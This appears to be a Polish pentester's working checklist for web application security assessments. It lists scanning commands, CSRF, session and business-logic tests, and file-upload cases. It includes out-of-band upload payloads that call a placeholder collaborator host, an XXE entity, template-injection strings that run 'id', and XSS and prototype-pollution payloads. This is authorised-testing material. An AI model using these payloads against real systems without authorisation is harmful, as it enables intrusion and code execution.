@@ -1,1 +1,557 @@
 
+skan
+
+WAF/Logi
+
+Polityka Haseł
+MFA
+
+______
+
+active skan / (włączone wtyczki: param miner, js miner, request smuggler)
+content discovery
+
+Search term – scan insertion portion
+
+Search term – DOM VAder
+
+Ataki na Host Header (Podmiana host przy password reset)   
+
+IDOR na kluczowym endpoincie z danymi (userID kogoś innego, ciasteczka sesyjne moje)
+
+Broken Access Control (roleId:X intruderowane)
+
+Param miner (secet headers, secret json/api params)
+
+Mass assigment
+
+Panel logowania – SQLi, parametr pollution, brute force, HTTP method/header tricks (X-HTTP-Method-Override, X-Forwarded-For, X-Original-URL, X-Rewrite-URL),  MFA verify z fikcyjnym tokenem (mfaToken: bypass), JSON structure manipulation (array zamiast obiektu),
+
+403 bypasser
+
+Ruch OOB
+
+Tokeny csrf
+
+Cache (może mechanizm na własne nagłówki  do manipulacji serwerem, czy cachowane sa tylko GET i bez danych wrazliwych)
+
+______
+
+ 
+
+ 
+
+ffuf -u https://example.pl/FUZZ -w ~/SecLists/Discovery/Web-Content/common.txt -o example_test_ffuf.html -of html
+
+ffuf -w /usr/share/wordlists/dirb/common.txt -u https://example.io/FUZZ -o wynik.html -of html
+
+-> /podkatalogi/FUZZ
+
+-> różne wordlisty (pod dedykowane technologie, pod API)
+
+ffuf -w /usr/share/wordlists/dirb/common.txt -u https://example.pl/FUZZ -o example.html -of html -replay-proxy http://127.0.0.1:8080
+
+ffuf -w /home/kali/Downloads/swagger.txt -u https://example.pl/FUZZ -o example_swagger_ffuf.html -of html -replay-proxy http://127.0.0.1:8080 -t 2
+
+nmap -p- -sC -sV -oN example_test_nmap example.pl
+
+nmap example.pl -sV -sC -Pn
+
+testssl --htmlfile example_testssl.html https://example.pl
+
+cd /home/kali/humble
+
+python3 humble.py -u https://example.pl -o html -of examplepl.html
+
+wpscan --url https://example.pl/ --http-auth login:haslo --api-token asdfghjkl -e vp,u,cb
+
+wafw00f
+
+ssh-audit example.pl
+
+nuclei
+
+fuff SWAGGER
+
+ 
+
+ 
+
+Tokeny csrf
+
+najpierw testujemy w repeaterze, dopiero jak znajdziemy metode to robimy CSRF PoC:
+
+usuniecie parametru tokenu
+usuniecie wartosci tokenu
+podanie losowej wartosci
+podanie starego/obcego tokenu (sprawdzamy czy jest polaczony z sesja)
+zmiana metody (CSRF w GET moze nie byc w ogole walidowany)​‌
+usuwamy referer w CSRF PoC (wtedy ofiara wysyla zadanie bez referera, wiec server apki weryfikuje jej zadanie z naszymi parametrami bez kontroli referera).
+ 
+
+CSRF - Change Email (prawdopodobnie usunięcie csrf + walidacja referera (<meta name="referrer" content="no-referrer">))
+
+ 
+
+ 
+
+token sesji
+
+czy nie jest w local storage (brak możliwości nadania flag)
+
+Czy jest odporne na bruteforce
+
+ 
+
+Nagłówki
+
+Flagi ciasteczek
+
+ 
+
+Business logic:
+2FA / forgot password / change passowrd /  password reset / change mail
+
+Brute force (czy działa rate limiting)
+Usunięcie całkowite parametru
+Stary kod
+Kod kogoś innego
+Pominięcie logiki biznesowej (np. krok wpisania kodu mfa)
+ 
+
+SANITACJA DANYCH – FORMULARZE - URL
+
+Weryfikacja poprawności filtrowania oraz sanityzacji danych przekazywanych przez użytkownika.
+Weryfikacja poprawności filtrowania danych wprowadzanych do formularzy.
+Weryfikacja występowania mechanizmu przeciwdziałającemu automatycznemu wysyłaniu formularzy (np. Captcha).
+Walidacja czy w proxy mogę zmienić adres email i tresc na payload
+ 
+
+SESJA
+
+Weryfikacja czasu życia sesji oraz mechanizmów automatycznego wygaszania - czy jest:
+Expires, Max-Age, 👉 Jeśli brak → session cookie (znika po zamknięciu przeglądarki)
+Weryfikacja sesji:  Brak unieważnienia sesji po wylogowaniu użytkownika np. Ciasteczko sesyjne .ASPXFORMSAUTH_DEV
+Flagi na ciasteczku sesyjnym
+ 
+
+ 
+
+Host Haeders injection
+
+ 
+
+PANELE ADMIN
+
+Weryfikacja dostępności paneli administracyjnych z sieci publicznej.
+ 
+
+ 
+
+PODATNE WTYCZKI
+
+jw
+INNE
+
+Odpytać o WAF, logi i dane osobowe czy są
+Nagłówki
+Test ssl
+Inwentaryzacja usług dostępnych w ramach testowanej infrastruktu
+HASŁA – NA KONIEC
+
+Weryfikacja polityki haseł użytkowników – wygenerować listę haseł niespelniajacych polityki
+Weryfikacja haseł – czy da się podmienić adres mail w repeaterze
+Weryfikacja haseł – czy jest ochrona brute force, testować hasla zgodne z polityką i np. zmieniac host/xforwardred host z każdym testem
+ 
+
+FORMULARZE
+
+Czy odporne na mail flood (czy jest captcha, czasem nie widziana z przeglądarki, ale działa po stronie servera)
+Czy z jednym CAPCHA w proxy możba wiele żądań
+Czy walidacja SQL, xss, ssti
+CSRF
+
+File UPLOAD1:
+
+ 
+
+ 
+
+Podmianka w proxy
+test.pdf (PDF) = Content-Type: application/pdf
+test.pdf (PDF) = Content-Type: text/html
+test.pdf (PDF) = Content-Type: application/x-httpd-php
+test.PDF (PDF) = Content-Type: application/pdf
+test.Pdf (PDF) = Content-Type: application/pdf
+test.aspx (PDF) = Content-Type: application/pdf
+test.html (testcontent) = Content-Type: text/html
+test.svg (testcontent) = Content-Type: image/svg+xml
+test.php (testcontent) = Content-Type: application/x-php
+test.exe (testcontent) = Content-Type: application/pdf
+test.phtml (PDF) = Content-Type: application/pdf
+test.config (testcontent) = Content-Type: application/xml
+.htaccess (PDF) = Content-Type: application/pdf
+test.pdf.html (PDF) = Content-Type: application/pdf
+test.pdf.exe (testcontent) = Content-Type: application/pdf
+../../../test.pdf (PDF) = Content-Type: application/pdf
+test.pdf (testcontent) = Content-Type: application/pdf
+test.jpg (testcontent) = Content-Type: image/jpeg
+testpustyplik.txt (testcontent) = Content-Type: text/plain
+ 
+
+File upload2:
+
+PHP
+
+Filename: test.php
+
+Content-Type: application/x-php
+
+Payload: <?php echo "UPLOAD_TEST_OK"; ?>
+
+ASPX
+
+Filename: test.aspx
+
+Content-Type: application/pdf
+
+Payload: <%@ Page Language="C#" %><% Response.Write("UPLOAD_TEST_OK"); %>
+
+HTML
+
+Filename: test.html
+
+Content-Type: text/html
+
+Payload: <h1>UPLOAD_TEST_OK</h1>
+
+SVG
+
+Filename: test.svg
+
+Content-Type: image/svg+xml
+
+Payload: <svg xmlns="http://www.w3.org/2000/svg"><text x="10" y="20">UPLOAD_TEST_OK</text></svg>
+
+PHTML
+
+Filename: test.phtml
+
+Content-Type: application/pdf
+
+Payload: <?php echo "UPLOAD_TEST_OK"; ?>
+
+PODWÓJNE ROZSZERZENIE
+
+Filename: test.pdf.php
+
+Content-Type: application/pdf
+
+Payload: <?php echo "UPLOAD_TEST_OK"; ?>
+
+PATH TRAVERSAL
+
+Filename: ../../../test.pdf
+
+Content-Type: application/pdf
+
+Payload: Poprawny plik PDF zawierający tekst UPLOAD_TEST_OK
+
+CONTENT-TYPE SPOOFING
+
+Filename: test.pdf
+
+Content-Type: application/x-httpd-php
+
+Payload: Poprawny plik PDF zawierający tekst UPLOAD_TEST_OK
+
+NIEPOPRAWNY FORMAT PDF
+
+Filename: test.pdf
+
+Content-Type: application/pdf
+
+Payload: UPLOAD_TEST_OK
+
+POWERSHELL
+
+Filename: test.ps1
+
+Content-Type: text/plain
+
+Payload: Write-Output "UPLOAD_TEST_OK"
+
+PLIK KONFIGURACYJNY
+
+Filename: test.config
+
+Content-Type: application/xml
+
+Payload: <configuration><appSettings><add key="UploadTest" value="UPLOAD_TEST_OK"/></appSettings></configuration>
+
+ 
+
+ 
+
+File Upload3 (OOB):
+
+PHP
+
+Filename: test.php
+
+Content-Type: application/x-php
+
+Payload:
+
+<?php
+
+file_get_contents("https://YOUR-COLLABORATOR.oastify.com/php");
+
+?>
+
+
+ASPX
+
+Filename: test.aspx
+
+Content-Type: application/pdf
+
+Payload:
+
+<%@ Page Language="C#" %>
+
+<%
+
+using (var client = new System.Net.WebClient()) {
+
+    client.DownloadString("https://YOUR-COLLABORATOR.oastify.com/aspx");
+
+}
+
+%>
+
+
+HTML
+
+Filename: test.html
+
+Content-Type: text/html
+
+Payload:
+
+<img src="https://YOUR-COLLABORATOR.oastify.com/html">
+
+
+SVG
+
+Filename: test.svg
+
+Content-Type: image/svg+xml
+
+Payload:
+
+<svg xmlns="http://www.w3.org/2000/svg">
+
+<image href="https://YOUR-COLLABORATOR.oastify.com/svg" width="100" height="100"/>
+
+</svg>
+
+
+PHTML
+
+Filename: test.phtml
+
+Content-Type: application/pdf
+
+Payload:
+
+<?php
+
+file_get_contents("https://YOUR-COLLABORATOR.oastify.com/phtml");
+
+?>
+
+
+PODWÓJNE ROZSZERZENIE
+
+Filename: test.pdf.php
+
+Content-Type: application/pdf
+
+Payload:
+
+<?php
+
+file_get_contents("https://YOUR-COLLABORATOR.oastify.com/double-extension");
+
+?>
+
+
+CONTENT-TYPE SPOOFING
+
+Filename: test.pdf
+
+Content-Type: application/x-httpd-php
+
+Payload:
+
+<?php
+
+file_get_contents("https://YOUR-COLLABORATOR.oastify.com/content-type");
+
+?>
+
+
+POWERSHELL
+
+Filename: test.ps1
+
+Content-Type: text/plain
+
+Payload:
+
+Invoke-WebRequest -Uri "https://YOUR-COLLABORATOR.oastify.com/powershell" -UseBasicParsing
+
+
+XML
+
+Filename: test.config
+
+Content-Type: application/xml
+
+Payload:
+
+<?xml version="1.0"?>
+
+<!DOCTYPE configuration [
+
+<!ENTITY oob SYSTEM "https://YOUR-COLLABORATOR.oastify.com/xml">
+
+]>
+
+<configuration>&oob;</configuration>
+
+
+HTML Z PODWÓJNYM ROZSZERZENIEM
+
+Filename: test.pdf.html
+
+Content-Type: application/pdf
+
+Payload:
+
+<img src="https://YOUR-COLLABORATOR.oastify.com/double-html">
+
+
+PATH TRAVERSAL
+
+Filename: ../../../test.pdf
+
+Content-Type: application/pdf
+
+Payload:
+
+Poprawny PDF zawierający tekst:
+
+https://YOUR-COLLABORATOR.oastify.com/traversal
+
+Ważne przy interpretacji:
+
+PHP, ASPX, PHTML i PowerShell: callback może wskazywać na wykonanie kodu, ale trzeba potwierdzić jego źródło.
+
+HTML i SVG: callback może pochodzić z przeglądarki użytkownika, nie z serwera.
+
+XML: callback może wskazywać na przetwarzanie zewnętrznych encji XML (XXE).
+
+PDF: sam tekst z adresem Collaboratora nie wywołuje żądania HTTP.
+
+Brak interakcji OOB nie oznacza automatycznie, że plik nie został przetworzony.
+
+ 
+
+ 
+
+ 
+
+ 
+
+CSP – ogolne zalecenia
+
+• usunięcie unsafe-eval z script-src i zastąpienie go mechanizmem nonce lub hash, • przeniesienie logiki opartej na eval() do statycznych plików .js hostowanych lokalnie.
+
+ 
+
+ 
+
+- Inwentaryzacja usług dostępnych w ramach testowanej infrastruktury - rekomendacje
+
+ 
+
+-fileupload
+
+ 
+
+- Brak unieważnienia sesji po wylogowaniu użytkownika ŚREDNIE (wklejenie po wylogowaniu starego ciasteczka i sprawdzenie czy jest dostep do chronionego zasobu)
+
+ 
+
+- podatne wtyczki/CVE/skan
+
+ 
+
+-payloady w formularzu request z odpowiedzia 200 – niskie
+
+ 
+
+Payloady:
+{{7*7}}
+
+${7*7}
+
+<%= 7*7 %>
+
+#{7*7}
+
+{{self}}
+
+{{this}}
+
+{{config}}
+
+{{constructor.constructor('return process')()}}
+
+{{constructor.constructor('return require("child_process").execSync("id")')()}}
+
+{{cycler.__init__.__globals__.os.popen('id').read()}}
+
+ 
+
+<script>alert(1)</script>
+
+"><script>alert(1)</script>
+
+';alert(1);//
+
+";alert(1);//
+
+<svg onload=alert(1)>
+
+"};alert(1);//
+
+'};alert(1);//
+
+ 
+
+__proto__[isAdmin]=true
+
+__proto__.isAdmin=true
+
+constructor.prototype.isAdmin=true
+
+{"__proto__":{"isAdmin":true}}
+
+{"constructor":{"prototype":{"isAdmin":true}}}
+
+__proto__[toString]=function(){alert(1)}
+
+__proto__[polluted]=yes
